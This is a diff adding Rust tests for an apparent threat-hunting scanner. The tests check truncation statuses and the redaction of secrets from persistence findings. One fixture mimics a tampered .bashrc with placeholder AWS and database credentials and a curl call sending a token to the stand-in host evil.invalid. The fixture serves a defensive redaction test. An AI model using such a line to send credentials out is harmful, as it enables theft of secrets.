+        #[cfg(unix)]
+        {
+            assert_eq!((&v_loop["status"], &v_loop["clean"]), (&serde_json::json!("partial"), &serde_json::json!(false)));
+            assert!(v_loop["truncation_reasons"].as_array().unwrap().iter().any(|r| r == "reparse_skipped"));
+            assert!(v_loop["skipped_scopes"].as_array().unwrap().iter().any(|s| s.as_str().unwrap_or("").contains("self_loop")));
+        }
+
+        let r_cap = base.join("cap_root");
+        fs::create_dir_all(&r_cap).unwrap();
+        for i in 0..5 {
+            fs::write(r_cap.join(format!("f{i}.exe")), b"MZ01234567890123456789").unwrap();
+        }
+        let h_over = TestHost {
+            disc: HuntDiscoveryResult { roots: vec![HuntRootSpec { path: r_cap.clone(), priority: 1 }], total_discovered: 1, ..Default::default() },
+            pers: HuntPersistenceResult::default(), limits: HuntLimits { max_hash_bytes: 8, ..Default::default() }, locked_name: None,
+        };
+        let v_over = run_q(&h_over, q_hash.clone());
+        assert_eq!((&v_over["status"], &v_over["clean"]), (&serde_json::json!("partial"), &serde_json::json!(false)));
+        assert!(v_over["truncation_reasons"].as_array().unwrap().iter().any(|r| r == "hash_size_cap"));
+
+        let h_rcap = TestHost {
+            disc: HuntDiscoveryResult { roots: vec![HuntRootSpec { path: r_cap, priority: 1 }], total_discovered: 1, ..Default::default() },
+            pers: HuntPersistenceResult::default(), limits: HuntLimits { max_files_per_root: 2, ..Default::default() }, locked_name: None,
+        };
+        let v_rcap = run_q(&h_rcap, q_hash.clone());
+        assert_eq!((&v_rcap["status"], &v_rcap["clean"]), (&serde_json::json!("partial"), &serde_json::json!(false)));
+        assert!(v_rcap["truncation_reasons"].as_array().unwrap().iter().any(|r| r == "root_file_cap"));
+
+        // 4) F2 unavailable caller extra_roots -> partial, clean=false, roots_completed < roots_discovered.
+        let h_f2 = TestHost {
+            disc: HuntDiscoveryResult {
+                roots: vec![], total_discovered: 0, truncated: true,
+                unavailable_extra_roots: vec![("/missing/vendor".into(), "requested_root_unavailable")],
+                skipped_scopes: vec![], truncation_reasons: vec![],
+            },
+            pers: HuntPersistenceResult::default(), limits: HuntLimits::default(), locked_name: None,
+        };
+        let v_f2 = run_q(&h_f2, q_hash);
+        assert_eq!((&v_f2["status"], &v_f2["clean"], &v_f2["roots_discovered"], &v_f2["roots_completed"]), (&serde_json::json!("partial"), &serde_json::json!(false), &serde_json::json!(1), &serde_json::json!(0)));
+        assert!(v_f2["skipped_scopes"].as_array().unwrap().iter().any(|s| s.as_str().unwrap_or("").contains("/missing/vendor")));
+
+        // 5) F4 persistence secret redaction: .bashrc env secrets never leak on wire.
+        let h_f4 = TestHost {
+            disc: HuntDiscoveryResult::default(),
+            pers: HuntPersistenceResult {
+                entries: vec![HuntPersistenceEntry {
+                    subtype: "shell_profile",
+                    location: "/home/alice/.bashrc".into(),
+                    detail: "export AWS_SECRET_ACCESS_KEY=AKIAIOSFODNN7EXAMPLE\nexport PGPASSWORD=SuperDbPass99\ncurl https://user:pw@evil.invalid/s?tok=9\n".into(),
+                }],
+                scanned: 1, ..Default::default()
+            },
+            limits: HuntLimits::default(), locked_name: None,
+        };
+        for term in ["bashrc", "AWS_SECRET", "evil.invalid"] {
+            let v_p = run_q(&h_f4, HuntQuery { sha256: None, name: None, persist: Some(term.into()), parent: None, extra_roots: vec![] });
+            let wire = v_p.to_string();
+            assert!(!wire.contains("AKIAIOSFODNN7EXAMPLE"), "AWS key leaked for term={term}: {wire}");
+            assert!(!wire.contains("SuperDbPass99"), "PGPASSWORD leaked for term={term}: {wire}");
+            assert!(!wire.contains("user:pw"), "URL creds leaked for term={term}: {wire}");
+        }
+        let _ = fs::remove_dir_all(&base);
+    }
 }
